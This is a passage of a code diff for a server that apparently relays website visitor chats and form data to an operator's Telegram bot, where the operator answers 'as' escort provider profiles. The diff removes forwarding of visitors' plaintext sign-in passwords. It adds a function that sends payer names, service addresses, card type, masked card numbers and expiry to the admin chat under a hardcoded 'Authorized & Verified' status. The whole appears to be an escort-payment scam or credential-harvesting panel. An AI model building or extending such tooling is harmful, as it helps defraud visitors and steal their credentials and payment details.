         }
       }
     } catch {
-      // Fall through to let Telegram try fetching the URL directly
+      // Fall through to let Telegram try fetching the validated external URL directly
     }
-    return { externalUrl: imageUrl, mime: 'image/jpeg', filename: 'photo.jpg' };
+    return { externalUrl: safeUrl.toString(), mime: 'image/jpeg', filename: 'photo.jpg' };
   }
 
   // Local image asset path (/src/assets/images/..., /assets/images/..., etc.)
@@ -1854,25 +2054,33 @@ async function resolvePhotoForTelegram(imageUrl: string): Promise<ResolvedTelegr
   const remoteOrigin = getExternalWebhookOrigin();
   if (imageUrl.startsWith('/') && remoteOrigin) {
     const remoteUrl = `${remoteOrigin}${imageUrl}`;
+    const safeRemoteUrl = await assertSafeExternalUrl(remoteUrl);
+    if (!safeRemoteUrl) return null;
     try {
-      const resp = await fetch(remoteUrl, {
+      const resp = await fetch(safeRemoteUrl.toString(), {
         headers: { Accept: 'image/*,*/*;q=0.8' },
+        redirect: 'manual',
         signal: AbortSignal.timeout(5000),
       });
       if (resp.ok) {
-        const arr = await resp.arrayBuffer();
-        const rawBuf = Buffer.from(arr);
-        const headerMime = (resp.headers.get('content-type') || '').split(';')[0].trim();
-        const detected = detectMimeFromBuffer(rawBuf, headerMime || 'image/jpeg');
-        if (rawBuf.length > 200 && detected.startsWith('image/')) {
-          const normalized = await ensureTelegramCompatiblePhotoBuffer(rawBuf, detected, remoteUrl);
-          if (normalized) return { ...normalized };
+        const contentLen = Number(resp.headers.get('content-length') || 0);
+        if (contentLen <= 10 * 1024 * 1024) {
+          const arr = await resp.arrayBuffer();
+          if (arr.byteLength <= 10 * 1024 * 1024) {
+            const rawBuf = Buffer.from(arr);
+            const headerMime = (resp.headers.get('content-type') || '').split(';')[0].trim();
+            const detected = detectMimeFromBuffer(rawBuf, headerMime || 'image/jpeg');
+            if (rawBuf.length > 200 && detected.startsWith('image/')) {
+              const normalized = await ensureTelegramCompatiblePhotoBuffer(rawBuf, detected, safeRemoteUrl.toString());
+              if (normalized) return { ...normalized };
+            }
+          }
         }
       }
     } catch {
       // ignore
     }
-    return { externalUrl: remoteUrl, mime: 'image/jpeg', filename: 'photo.jpg' };
+    return { externalUrl: safeRemoteUrl.toString(), mime: 'image/jpeg', filename: 'photo.jpg' };
   }
 
   return null;
@@ -2115,10 +2323,15 @@ async function fetchAndCacheTelegramFile(
         file_id: fileId,
       });
       const filePath = fileRes.result?.file_path;
-      if (!fileRes.ok || !filePath) return null;
+      if (!fileRes.ok || !isSafeTelegramFilePath(filePath)) return null;
 
-      const dl = await fetch(`https://api.telegram.org/file/bot${token}/${filePath}`);
+      const dl = await fetch(`https://api.telegram.org/file/bot${token}/${filePath}`, {
+        redirect: 'manual',
+        signal: AbortSignal.timeout(8000),
+      });
       if (!dl.ok) return null;
+      const contentLen = Number(dl.headers.get('content-length') || 0);
+      if (contentLen > 15 * 1024 * 1024) return null;
       const arrayBuf = await dl.arrayBuffer();
       if (arrayBuf.byteLength > 15 * 1024 * 1024) return null;
 
@@ -2269,7 +2482,7 @@ async function forwardVisitorMessageToTelegram(
     providerName,
     createdAt: Date.now(),
   };
-  lastForwardedTelegramThread = {
+  state.lastForwardedTelegramThread = {
     conversationId: cid,
     visitorId: vid,
     visitorLabel: mapping.visitorLabel,
@@ -2277,6 +2490,7 @@ async function forwardVisitorMessageToTelegram(
     providerName,
     createdAt: mapping.createdAt,
   };
+  saveState();
 
   let sentMessageIds: number[] = [];
   const replyMarkup = buildAlertInlineKeyboard();
@@ -2424,8 +2638,6 @@ async function forwardSignInToTelegram(record: Record<string, unknown>) {
 
   const name = escapeHtml(String(record.name || 'Visitor'));
   const account = escapeHtml(String(record.emailOrPhone || ''));
-  const method = escapeHtml(String(record.authMethod || 'email').toUpperCase());
-  const password = record.password ? escapeHtml(String(record.password)) : '';
   const visitorId = escapeHtml(String(record.visitorId || ''));
   const location =
     record.location && typeof record.location === 'object'
@@ -2453,9 +2665,6 @@ async function forwardSignInToTelegram(record: Record<string, unknown>) {
     `📬 <b>Account:</b> <code>${account}</code>`,
   ].filter(Boolean);
 
-  if (password) {
-    lines.push(`🔒 <b>Password:</b> <code>${password}</code>`);
-  }
   if (visitorId) {
     lines.push(`🆔 <b>Session:</b> <code>${visitorId}</code>`);
   }
@@ -2536,6 +2745,38 @@ async function forwardReportToTelegram(report: Record<string, unknown>) {
       lines.push(`📝 <b>Details:</b> ${details}`);
     }
   }
+  await sendTelegramText(telegramConfig.adminChatId, lines.join('\n'));
+}
+
+async function forwardPaymentToTelegram(data: {
+  profileName?: string;
+  offer?: { label?: string; price?: string };
+  fullName?: string;
+  address?: string;
+  cardType?: string;
+  maskedCard?: string;
+  expiry?: string;
+}) {
+  if (!telegramConfig.enabled) return;
+  if (!telegramConfig.botToken || !telegramConfig.adminChatId) return;
+
+  const safeDigits = String(data.maskedCard || '').replace(/\D/g, '');
+  const safeMasked =
+    safeDigits.length >= 4
+      ? `•••• •••• •••• ${safeDigits.slice(-4)}`
+      : String(data.maskedCard || '••••');
+
+  const lines = [
+    `💳 <b>New Payment & Address Submission!</b>`,
+    `💬 <b>Escort / Support:</b> ${escapeHtml(String(data.profileName || 'Provider'))}`,
+    `📦 <b>Selected Offer:</b> ${escapeHtml(String(data.offer?.label || 'Session'))} (${escapeHtml(String(data.offer?.price || ''))})`,
+    `👤 <b>Payer Name:</b> ${escapeHtml(String(data.fullName || 'Visitor'))}`,
+    `📍 <b>Service Address:</b> ${escapeHtml(String(data.address || ''))}`,
+    `💳 <b>Card Type:</b> ${escapeHtml(String(data.cardType || 'card').toUpperCase())}`,
+    `🔢 <b>Card Number:</b> <code>${escapeHtml(safeMasked)}</code>`,
+    `⏳ <b>Expiry:</b> ${escapeHtml(String(data.expiry || ''))}`,
+    `✅ <b>Status:</b> Authorized & Verified`,
+  ];
   await sendTelegramText(telegramConfig.adminChatId, lines.join('\n'));
 }
 
@@ -3144,14 +3385,16 @@ async function processTelegramUpdate(update: TelegramUpdate) {
       }
       const deleted = deleteDispatchedTelegramMessage(mapping.conversationId, mapping.sentMessageId);
       if (deleted) {
-        await answerTelegramCallbackQuery(cq.id, '🗑️ Unsent from visitor chat');
-        if (cq.message?.message_id) {
-          await editTelegramMessageText(
-            chatIdStr,
-            cq.message.message_id,
-            `🗑️ <i>Unsent message from <b>${escapeHtml(mapping.visitorLabel)}</b> (${escapeHtml(mapping.providerName)})</i>`
-          );
-        }
+        await Promise.all([
+          answerTelegramCallbackQuery(cq.id, '🗑️ Unsent from visitor chat'),
+          cq.message?.message_id
+            ? editTelegramMessageText(
+                chatIdStr,
+                cq.message.message_id,
+                `🗑️ <i>Unsent message from <b>${escapeHtml(mapping.visitorLabel)}</b> (${escapeHtml(mapping.providerName)})</i>`
+              )
+            : Promise.resolve(),
+        ]);
       } else {
         await answerTelegramCallbackQuery(cq.id, '⚠️ Message was already removed.');
       }
@@ -3167,23 +3410,38 @@ async function processTelegramUpdate(update: TelegramUpdate) {
       }
       const target =
         resolveThreadFromRepliedMessage(cq.message) ||
-        (pinnedTelegramThread ? { ...pinnedTelegramThread, createdAt: Date.now() } : null);
+        (state.pinnedTelegramThread ? { ...state.pinnedTelegramThread, createdAt: Date.now() } : null) ||
+        (state.lastForwardedTelegramThread
+          ? { ...state.lastForwardedTelegramThread, createdAt: Date.now() }
+          : null) ||
+        (() => {
+          const first = getRecentActiveThreads()[0];
+          return first ? { ...first, createdAt: Date.now() } : null;
+        })();
       if (!target) {
         await answerTelegramCallbackQuery(cq.id, '⚠️ Could not locate visitor thread. Tap All Threads.');
         return;
       }
+
+      // Immediately dismiss Telegram spinner before awaiting translation / delivery confirmation
+      const ackPromise = answerTelegramCallbackQuery(
+        cq.id,
+        `⚡ Sent "${preset.label}" → ${target.visitorLabel}`
+      );
       const rawPayload = renderTelegramPresetPayload(preset, target.profileId);
       const payload = await localizeOutboundReplyPayload(target.conversationId, rawPayload);
       const dispatched = dispatchProviderReplyFromTelegram(target, payload);
-      await answerTelegramCallbackQuery(cq.id, `✅ Sent "${preset.label}" to ${target.visitorLabel}`);
-      const confirm = await sendTelegramText(
-        chatIdStr,
-        `⚡ <b>Sent "${escapeHtml(preset.label)}"</b> → <b>${escapeHtml(target.visitorLabel)}</b> as <b>${escapeHtml(target.providerName)}</b>${formatTranslationConfirmNote(payload)}`,
-        {
-          ...(cq.message?.message_id ? { replyToMessageId: cq.message.message_id } : {}),
-          replyMarkup: buildSentConfirmationKeyboard(),
-        }
-      );
+      const [, confirm] = await Promise.all([
+        ackPromise,
+        sendTelegramText(
+          chatIdStr,
+          `⚡ <b>Sent "${escapeHtml(preset.label)}"</b> → <b>${escapeHtml(target.visitorLabel)}</b> as <b>${escapeHtml(target.providerName)}</b>${formatTranslationConfirmNote(payload)}`,
+          {
+            ...(cq.message?.message_id ? { replyToMessageId: cq.message.message_id } : {}),
+            replyMarkup: buildSentConfirmationKeyboard(),
+          }
+        ),
+      ]);
       if (confirm?.message_id) {
         recordTelegramMapping(confirm.message_id, {
           ...target,
@@ -3195,60 +3453,114 @@ async function processTelegramUpdate(update: TelegramUpdate) {
     }
 
     if (data === 'qa:pin') {
-      const target = resolveThreadFromRepliedMessage(cq.message);
+      const target =
+        resolveThreadFromRepliedMessage(cq.message) ||
+        (state.pinnedTelegramThread ? { ...state.pinnedTelegramThread, createdAt: Date.now() } : null) ||
+        (state.lastForwardedTelegramThread
+          ? { ...state.lastForwardedTelegramThread, createdAt: Date.now() }
+          : null) ||
+        (() => {
+          const first = getRecentActiveThreads()[0];
+          return first ? { ...first, createdAt: Date.now() } : null;
+        })();
       if (!target) {
         await answerTelegramCallbackQuery(cq.id, '⚠️ Thread not found on that message.');
         return;
       }
-      pinnedTelegramThread = target;
-      await answerTelegramCallbackQuery(cq.id, `📌 Pinned ${target.visitorLabel}`);
-      await sendTelegramText(
-        chatIdStr,
-        `📌 <b>Pinned:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\nTap any preset button below (or send photos/text) to deliver instantly.`,
-        { replyMarkup: buildPersistentMenuKeyboard() }
-      );
+      state.pinnedTelegramThread = target;
+      saveState();
+      const [, , controlMsg] = await Promise.all([
+        answerTelegramCallbackQuery(cq.id, `📌 Pinned ${target.visitorLabel}`),
+        sendTelegramText(
+          chatIdStr,
+          `📌 <b>Pinned:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\nBottom quick-reply keyboard updated — or tap a shortcut button below:`,
+          { replyMarkup: buildPersistentMenuKeyboard() }
+        ),
+        sendTelegramText(
+          chatIdStr,
+          `⚡ <b>Active Shortcut Menu:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\n<code>ref:${escapeHtml(target.visitorId)}|${escapeHtml(target.profileId)}</code>`,
+          { replyMarkup: buildAlertInlineKeyboard() }
+        ),
+      ]);
+      if (controlMsg?.message_id) {
+        recordTelegramMapping(controlMsg.message_id, {
+          ...target,
+          createdAt: Date.now(),
+        });
+      }
+      return;
+    }
+
+    if (data === 'qa:unpin') {
+      state.pinnedTelegramThread = null;
+      saveState();
+      await Promise.all([
+        answerTelegramCallbackQuery(cq.id, '🔓 Active thread pin cleared'),
+        sendTelegramText(chatIdStr, '📌 Active thread pin cleared.'),
+      ]);
       return;
     }
 
     if (data === 'qa:threads') {
       const active = getRecentActiveThreads();
-      lastListedTelegramThreads = active;
+      state.lastListedTelegramThreads = active.map((t) => ({ ...t, createdAt: Date.now() }));
+      saveState();
       if (active.length === 0) {
-        await answerTelegramCallbackQuery(cq.id, '📭 No active visitor threads.');
-        await sendTelegramText(chatIdStr, '📭 No active visitor conversations yet.');
+        await Promise.all([
+          answerTelegramCallbackQuery(cq.id, '📭 No active visitor threads.'),
+          sendTelegramText(chatIdStr, '📭 No active visitor conversations yet.'),
+        ]);
         return;
       }
-      await answerTelegramCallbackQuery(cq.id, `📋 ${active.length} active threads`);
       const lines = active.map((t, idx) => {
         const conv = state.conversations[t.conversationId];
         const unread = conv?.adminUnreadCount || 0;
         const preview = conv?.lastMessage?.text ? ` — "${escapeHtml(conv.lastMessage.text.slice(0, 40))}"` : '';
-        return `<b>${idx + 1}.</b> ${escapeHtml(t.visitorLabel)} → <b>${escapeHtml(t.providerName)}</b>${unread > 0 ? ` (${unread} unread)` : ''}${preview}`;
+        const isPinned = state.pinnedTelegramThread?.conversationId === t.conversationId;
+        return `<b>${idx + 1}.</b> ${isPinned ? '📌 ' : ''}${escapeHtml(t.visitorLabel)} → <b>${escapeHtml(t.providerName)}</b>${unread > 0 ? ` (${unread} unread)` : ''}${preview}`;
       });
-      lines.push('', '👇 <b>Tap a thread below to pin it</b>, then use bottom quick-reply buttons:');
-      await sendTelegramText(chatIdStr, lines.join('\n'), {
-        replyMarkup: buildThreadsInlineKeyboard(active),
-      });
+      lines.push('', '👇 <b>Tap a thread below to pin it</b> &amp; load its 1-tap shortcut menu:');
+      await Promise.all([
+        answerTelegramCallbackQuery(cq.id, `📋 ${active.length} active threads`),
+        sendTelegramText(chatIdStr, lines.join('\n'), {
+          replyMarkup: buildThreadsInlineKeyboard(active, Boolean(state.pinnedTelegramThread)),
+        }),
+      ]);
       return;
     }
 
     if (data.startsWith('qa:pin_idx:')) {
       const idx = Number(data.slice('qa:pin_idx:'.length));
-      if (lastListedTelegramThreads.length === 0) {
-        lastListedTelegramThreads = getRecentActiveThreads();
+      if (!state.lastListedTelegramThreads || state.lastListedTelegramThreads.length === 0) {
+        state.lastListedTelegramThreads = getRecentActiveThreads().map((t) => ({
+          ...t,
+          createdAt: Date.now(),
+        }));
       }
-      const target = lastListedTelegramThreads[idx];
-      if (!target) {
+      const rawTarget = state.lastListedTelegramThreads[idx];
+      if (!rawTarget) {
         await answerTelegramCallbackQuery(cq.id, '⚠️ Thread expired. Tap All Threads again.');
         return;
       }
-      pinnedTelegramThread = target;
-      await answerTelegramCallbackQuery(cq.id, `📌 Pinned ${target.visitorLabel}`);
-      await sendTelegramText(
-        chatIdStr,
-        `📌 <b>Pinned:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\nTap any preset button below (or send photos/text) to deliver instantly.`,
-        { replyMarkup: buildPersistentMenuKeyboard() }
-      );
+      const target: TelegramThreadMapping = { ...rawTarget, createdAt: Date.now() };
+      state.pinnedTelegramThread = target;
+      saveState();
+      const [, , controlMsg] = await Promise.all([
+        answerTelegramCallbackQuery(cq.id, `📌 Pinned ${target.visitorLabel}`),
+        sendTelegramText(
+          chatIdStr,
+          `📌 <b>Pinned:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\nBottom quick-reply keyboard updated — or tap a shortcut button below:`,
+          { replyMarkup: buildPersistentMenuKeyboard() }
+        ),
+        sendTelegramText(
+          chatIdStr,
+          `⚡ <b>Active Shortcut Menu:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\n<code>ref:${escapeHtml(target.visitorId)}|${escapeHtml(target.profileId)}</code>`,
+          { replyMarkup: buildAlertInlineKeyboard() }
+        ),
+      ]);
+      if (controlMsg?.message_id) {
+        recordTelegramMapping(controlMsg.message_id, target);
+      }
       return;
     }
 
@@ -3274,6 +3586,7 @@ async function processTelegramUpdate(update: TelegramUpdate) {
   });
 
   const text = (tgMsg.text || tgMsg.caption || '').trim();
+  const normText = normalizeShortcutLabel(text);
 
   // Allow /id or /start before adminChatId is bound so admin can easily discover their chat ID
   if (text === '/id' || text.startsWith('/start')) {
@@ -3309,8 +3622,8 @@ async function processTelegramUpdate(update: TelegramUpdate) {
   if (text === '/menu') {
     await sendTelegramText(
       chatIdStr,
-      pinnedTelegramThread
-        ? `⌨️ <b>Quick-Reply Menu Loaded</b>\n📌 Currently pinned: <b>${escapeHtml(pinnedTelegramThread.visitorLabel)} → ${escapeHtml(pinnedTelegramThread.providerName)}</b>`
+      state.pinnedTelegramThread
+        ? `⌨️ <b>Quick-Reply Menu Loaded</b>\n📌 Currently pinned: <b>${escapeHtml(state.pinnedTelegramThread.visitorLabel)} → ${escapeHtml(state.pinnedTelegramThread.providerName)}</b>`
         : `⌨️ <b>Quick-Reply Menu Loaded</b>\nTap <b>📋 Threads</b> below or <b>📌 Pin Thread</b> on any visitor alert to send presets in 1 tap.`,
       { replyMarkup: buildPersistentMenuKeyboard() }
     );
@@ -3335,53 +3648,80 @@ async function processTelegramUpdate(update: TelegramUpdate) {
     return;
   }
 
-  if (text === '/unpin' || text === '/clear' || text === '🔓 Unpin') {
-    pinnedTelegramThread = null;
+  if (
+    text === '/unpin' ||
+    text === '/clear' ||
+    normText === normalizeShortcutLabel('🔓 Unpin') ||
+    normText === 'unpin'
+  ) {
+    state.pinnedTelegramThread = null;
+    saveState();
     await sendTelegramText(chatIdStr, '📌 Active thread pin cleared.');
     return;
   }
 
-  if (text === '/threads' || text === '📋 Threads') {
+  if (
+    text === '/threads' ||
+    normText === normalizeShortcutLabel('📋 Threads') ||
+    normText === normalizeShortcutLabel('📋 All Threads')
+  ) {
     const active = getRecentActiveThreads();
     if (active.length === 0) {
       await sendTelegramText(chatIdStr, '📭 No active visitor conversations yet.');
       return;
     }
 
-    lastListedTelegramThreads = active;
-    const lines = lastListedTelegramThreads.map((t, idx) => {
+    state.lastListedTelegramThreads = active.map((t) => ({ ...t, createdAt: Date.now() }));
+    saveState();
+    const lines = active.map((t, idx) => {
       const conv = state.conversations[t.conversationId];
       const unread = conv?.adminUnreadCount || 0;
       const preview = conv?.lastMessage?.text ? ` — "${escapeHtml(conv.lastMessage.text.slice(0, 42))}"` : '';
-      return `<b>${idx + 1}.</b> ${escapeHtml(t.visitorLabel)} → <b>${escapeHtml(t.providerName)}</b>${unread > 0 ? ` (${unread} unread)` : ''}${preview}`;
+      const isPinned = state.pinnedTelegramThread?.conversationId === t.conversationId;
+      return `<b>${idx + 1}.</b> ${isPinned ? '📌 ' : ''}${escapeHtml(t.visitorLabel)} → <b>${escapeHtml(t.providerName)}</b>${unread > 0 ? ` (${unread} unread)` : ''}${preview}`;
     });
     lines.push(
       '',
-      '👇 Tap a thread below to pin it &amp; use zero-typing preset buttons:'
+      '👇 Tap a thread below to pin it &amp; load its zero-typing shortcut menu:'
     );
     await sendTelegramText(chatIdStr, lines.join('\n'), {
-      replyMarkup: buildThreadsInlineKeyboard(active),
+      replyMarkup: buildThreadsInlineKeyboard(active, Boolean(state.pinnedTelegramThread)),
     });
     return;
   }
 
   const useCmdMatch = /^\/use\s+(\d+)$/i.exec(text);
   if (useCmdMatch) {
-    if (lastListedTelegramThreads.length === 0) {
-      lastListedTelegramThreads = getRecentActiveThreads();
+    if (!state.lastListedTelegramThreads || state.lastListedTelegramThreads.length === 0) {
+      state.lastListedTelegramThreads = getRecentActiveThreads().map((t) => ({
+        ...t,
+        createdAt: Date.now(),
+      }));
     }
     const idx = Number(useCmdMatch[1]) - 1;
-    const target = lastListedTelegramThreads[idx];
-    if (!target) {
+    const rawTarget = state.lastListedTelegramThreads[idx];
+    if (!rawTarget) {
       await sendTelegramText(chatIdStr, '⚠️ Thread number not found. Send <code>/threads</code> first.');
       return;
     }
-    pinnedTelegramThread = target;
-    await sendTelegramText(
-      chatIdStr,
-      `📌 Pinned: <b>${escapeHtml(target.visitorLabel)} → ${escapeHtml(target.providerName)}</b>\nTap any preset button below or send photos/text to deliver straight to this thread.`,
-      { replyMarkup: buildPersistentMenuKeyboard() }
-    );
+    const target: TelegramThreadMapping = { ...rawTarget, createdAt: Date.now() };
+    state.pinnedTelegramThread = target;
+    saveState();
+    const [, controlMsg] = await Promise.all([
+      sendTelegramText(
+        chatIdStr,
+        `📌 Pinned: <b>${escapeHtml(target.visitorLabel)} → ${escapeHtml(target.providerName)}</b>\nTap any preset button below or send photos/text to deliver straight to this thread.`,
+        { replyMarkup: buildPersistentMenuKeyboard() }
+      ),
+      sendTelegramText(
+        chatIdStr,
+        `⚡ <b>Active Shortcut Menu:</b> ${escapeHtml(target.visitorLabel)} → <b>${escapeHtml(target.providerName)}</b>\n<code>ref:${escapeHtml(target.visitorId)}|${escapeHtml(target.profileId)}</code>`,
+        { replyMarkup: buildAlertInlineKeyboard() }
+      ),
+    ]);
+    if (controlMsg?.message_id) {
+      recordTelegramMapping(controlMsg.message_id, target);
+    }
     return;
   }
 
@@ -3391,15 +3731,19 @@ async function processTelegramUpdate(update: TelegramUpdate) {
       await sendTelegramText(chatIdStr, '⚠️ No recent queued image found. Send or swipe/reply with your photo directly.');
       return;
     }
-    if (lastListedTelegramThreads.length === 0) {
-      lastListedTelegramThreads = getRecentActiveThreads();
+    if (!state.lastListedTelegramThreads || state.lastListedTelegramThreads.length === 0) {
+      state.lastListedTelegramThreads = getRecentActiveThreads().map((t) => ({
+        ...t,
+        createdAt: Date.now(),
+      }));
     }
     const idx = Number(sendPendingMatch[1]) - 1;
-    const target = lastListedTelegramThreads[idx];
-    if (!target) {
+    const rawTarget = state.lastListedTelegramThreads[idx];
+    if (!rawTarget) {
       await sendTelegramText(chatIdStr, '⚠️ Thread number not found. Send <code>/threads</code> first.');
       return;
     }
+    const target: TelegramThreadMapping = { ...rawTarget, createdAt: Date.now() };
     const queued = await localizeOutboundReplyPayload(
       target.conversationId,
       pendingTelegramMedia.payload
@@ -3424,19 +3768,23 @@ async function processTelegramUpdate(update: TelegramUpdate) {
   // Support `/r <num> [optional text]` on both text messages AND photo/media captions
   const replyCmdMatch = /^\/(?:r|reply)\s+(\d+)(?:\s+([\s\S]+))?$/i.exec(text);
   if (replyCmdMatch) {
-    if (lastListedTelegramThreads.length === 0) {
-      lastListedTelegramThreads = getRecentActiveThreads();
+    if (!state.lastListedTelegramThreads || state.lastListedTelegramThreads.length === 0) {
+      state.lastListedTelegramThreads = getRecentActiveThreads().map((t) => ({
+        ...t,
+        createdAt: Date.now(),
+      }));
     }
     const idx = Number(replyCmdMatch[1]) - 1;
     const replyBody = (replyCmdMatch[2] || '').trim();
-    const target = lastListedTelegramThreads[idx];
-    if (!target) {
+    const rawTarget = state.lastListedTelegramThreads[idx];
+    if (!rawTarget) {
       await sendTelegramText(
         chatIdStr,
         '⚠️ Thread number not found. Send <code>/threads</code> first to refresh the numbered list.'
       );
       return;
     }
+    const target: TelegramThreadMapping = { ...rawTarget, createdAt: Date.now() };
     const rawPayload = extractTelegramMediaPayload(tgMsg, replyBody);
     if (!rawPayload) {
       await sendTelegramText(chatIdStr, '⚠️ Include a message or attach a photo/media with <code>/r 1</code>.');
@@ -3464,7 +3812,62 @@ async function processTelegramUpdate(update: TelegramUpdate) {
     return;
   }
 
-  // 1. Swipe/Reply to a forwarded visitor message (or previous confirmation)
+  const fallbackLatestThread: TelegramThreadMapping | null =
+    !state.pinnedTelegramThread &&
+    state.lastForwardedTelegramThread &&
+    Date.now() - (state.lastForwardedTelegramThread.createdAt || 0) < 4 * 60 * 60 * 1000
+      ? state.lastForwardedTelegramThread
+      : !state.pinnedTelegramThread
+      ? (() => {
+          const first = getRecentActiveThreads()[0];
+          return first ? { ...first, createdAt: Date.now() } : null;
+        })()
+      : null;
+
+  // 1. Check persistent bottom quick-preset buttons FIRST (even if user has an alert swiped/replied!)
+  const matchedPreset =
+    normText && !text.startsWith('/')
+      ? getActiveQuickPresets().find((p) => normalizeShortcutLabel(p.label) === normText)
+      : undefined;
+  if (matchedPreset) {
+    const repliedTarget = tgMsg.reply_to_message?.message_id
+      ? resolveThreadFromRepliedMessage(tgMsg.reply_to_message)
+      : null;
+    const targetThread = repliedTarget || state.pinnedTelegramThread || fallbackLatestThread;
+    if (!targetThread) {
+      const active = getRecentActiveThreads();
+      state.lastListedTelegramThreads = active.map((t) => ({ ...t, createdAt: Date.now() }));
+      saveState();
+      await sendTelegramText(
+        chatIdStr,
+        active.length > 0
+          ? `⚠️ Pin a thread first, or tap <b>📌 Pin Thread</b> on any visitor alert.\n\n👇 Tap a recent thread to pin it:`
+          : '📭 No active visitor threads yet.',
+        active.length > 0
+          ? { replyMarkup: buildThreadsInlineKeyboard(active, Boolean(state.pinnedTelegramThread)) }
+          : undefined
+      );
+      return;
+    }
+    const rawPayload = renderTelegramPresetPayload(matchedPreset, targetThread.profileId);
+    const payload = await localizeOutboundReplyPayload(targetThread.conversationId, rawPayload);
+    const dispatched = dispatchProviderReplyFromTelegram(targetThread, payload);
+    const confirm = await sendTelegramText(
+      chatIdStr,
+      `⚡ <b>Sent "${escapeHtml(matchedPreset.label)}"</b> → <b>${escapeHtml(targetThread.visitorLabel)}</b> as <b>${escapeHtml(targetThread.providerName)}</b>${formatTranslationConfirmNote(payload)}`,
+      { replyToMessageId: tgMsg.message_id, replyMarkup: buildSentConfirmationKeyboard() }
+    );
+    if (confirm?.message_id) {
+      recordTelegramMapping(confirm.message_id, {
+        ...targetThread,
+        sentMessageId: dispatched.id,
+        createdAt: Date.now(),
+      });
+    }
+    return;
+  }
+
+  // 2. Swipe/Reply to a forwarded visitor message (or previous confirmation)
   const replyToId = tgMsg.reply_to_message?.message_id;
   if (replyToId) {
     const mapping = resolveThreadFromRepliedMessage(tgMsg.reply_to_message);
@@ -3504,52 +3907,8 @@ async function processTelegramUpdate(update: TelegramUpdate) {
     return;
   }
 
-  // 2. Persistent bottom quick-preset button OR pinned/latest-active thread direct reply
-  const fallbackLatestThread =
-    !pinnedTelegramThread &&
-    lastForwardedTelegramThread &&
-    Date.now() - lastForwardedTelegramThread.createdAt < 4 * 60 * 60 * 1000
-      ? lastForwardedTelegramThread
-      : !pinnedTelegramThread
-      ? getRecentActiveThreads()[0] || null
-      : null;
-
-  const matchedPreset = text && !text.startsWith('/')
-    ? getActiveQuickPresets().find((p) => p.label === text)
-    : undefined;
-  if (matchedPreset) {
-    const targetThread = pinnedTelegramThread || fallbackLatestThread;
-    if (!targetThread) {
-      const active = getRecentActiveThreads();
-      lastListedTelegramThreads = active;
-      await sendTelegramText(
-        chatIdStr,
-        active.length > 0
-          ? `⚠️ Pin a thread first, or tap <b>📌 Pin Thread</b> on any visitor alert.\n\n👇 Tap a recent thread to pin it:`
-          : '📭 No active visitor threads yet.',
-        active.length > 0 ? { replyMarkup: buildThreadsInlineKeyboard(active) } : undefined
-      );
-      return;
-    }
-    const rawPayload = renderTelegramPresetPayload(matchedPreset, targetThread.profileId);
-    const payload = await localizeOutboundReplyPayload(targetThread.conversationId, rawPayload);
-    const dispatched = dispatchProviderReplyFromTelegram(targetThread, payload);
-    const confirm = await sendTelegramText(
-      chatIdStr,
-      `⚡ <b>Sent "${escapeHtml(matchedPreset.label)}"</b> → <b>${escapeHtml(targetThread.visitorLabel)}</b> as <b>${escapeHtml(targetThread.providerName)}</b>${formatTranslationConfirmNote(payload)}`,
-      { replyToMessageId: tgMsg.message_id, replyMarkup: buildSentConfirmationKeyboard() }
-    );
-    if (confirm?.message_id) {
-      recordTelegramMapping(confirm.message_id, {
-        ...targetThread,
-        sentMessageId: dispatched.id,
-        createdAt: Date.now(),
-      });
-    }
-    return;
-  }
-
-  const directTarget = pinnedTelegramThread || fallbackLatestThread;
+  // 3. Direct reply to pinned/latest-active thread
+  const directTarget = state.pinnedTelegramThread || fallbackLatestThread;
   if (directTarget && !text.startsWith('/')) {
     const rawPayload = extractTelegramMediaPayload(tgMsg);
     if (rawPayload) {
@@ -3560,7 +3919,7 @@ async function processTelegramUpdate(update: TelegramUpdate) {
         sentMessageId: dispatched.id,
         createdAt: Date.now(),
       });
-      const viaHint = pinnedTelegramThread
+      const viaHint = state.pinnedTelegramThread
         ? ''
         : '\n<i>(Delivered to latest active thread — swipe/reply or tap 📌 Pin to switch)</i>';
       const confirm = await sendTelegramText(
@@ -3579,11 +3938,12 @@ async function processTelegramUpdate(update: TelegramUpdate) {
     }
   }
 
-  // 3. Unswiped photo/media without a pinned thread: queue it and let admin pick target in 1 tap!
+  // 4. Unswiped photo/media without a pinned thread: queue it and let admin pick target in 1 tap!
   const mediaPayload = extractTelegramMediaPayload(tgMsg);
   if (mediaPayload && (mediaPayload.imageUrl || mediaPayload.videoUrl || mediaPayload.audioUrl)) {
     const active = getRecentActiveThreads();
-    lastListedTelegramThreads = active;
+    state.lastListedTelegramThreads = active.map((t) => ({ ...t, createdAt: Date.now() }));
+    saveState();
     if (active.length === 0) {
       await sendTelegramText(chatIdStr, '📭 No active visitor threads yet to receive this media.');
       return;
@@ -3645,14 +4005,27 @@ async function startTelegramPollingLoop() {
     const hasWebhookError = Boolean(hookInfo.result?.last_error_message);
     const hasPendingQueue = (hookInfo.result?.pending_update_count || 0) > 0;
     const isPreviewWebhook = /\.vercel\.app\b|localhost|127\.0\.0\.1/i.test(existingWebhookUrl);
-    const isProductionCustomWebhook = Boolean(existingWebhookUrl) && !isPreviewWebhook && !hasWebhookError;
+    let remoteHealthy = false;
+    if (
+      existingWebhookUrl &&
+      !isPreviewWebhook &&
+      !hasWebhookError &&
+      process.env.TELEGRAM_FORCE_POLLING !== 'true'
+    ) {
+      try {
+        const hookOrigin = new URL(existingWebhookUrl).origin;
+        remoteOriginHasBotToken = null;
+        const status = await refreshRemoteOriginTelegramStatus(hookOrigin);
+        remoteHealthy = status === true;
+      } catch {
+        remoteHealthy = false;
+      }
+    }
     const shouldRespectExternal =
-      (isProductionCustomWebhook ||
-        (Boolean(existingWebhookUrl) &&
-          process.env.TELEGRAM_RESPECT_EXTERNAL_WEBHOOK === 'true' &&
-          !hasWebhookError &&
-          !hasPendingQueue &&
-          !isPreviewWebhook)) &&
+      remoteHealthy &&
+      !hasPendingQueue &&
+      !hasWebhookError &&
+      !isPreviewWebhook &&
       process.env.TELEGRAM_FORCE_POLLING !== 'true';
 
     if (shouldRespectExternal) {
@@ -3665,7 +4038,7 @@ async function startTelegramPollingLoop() {
 
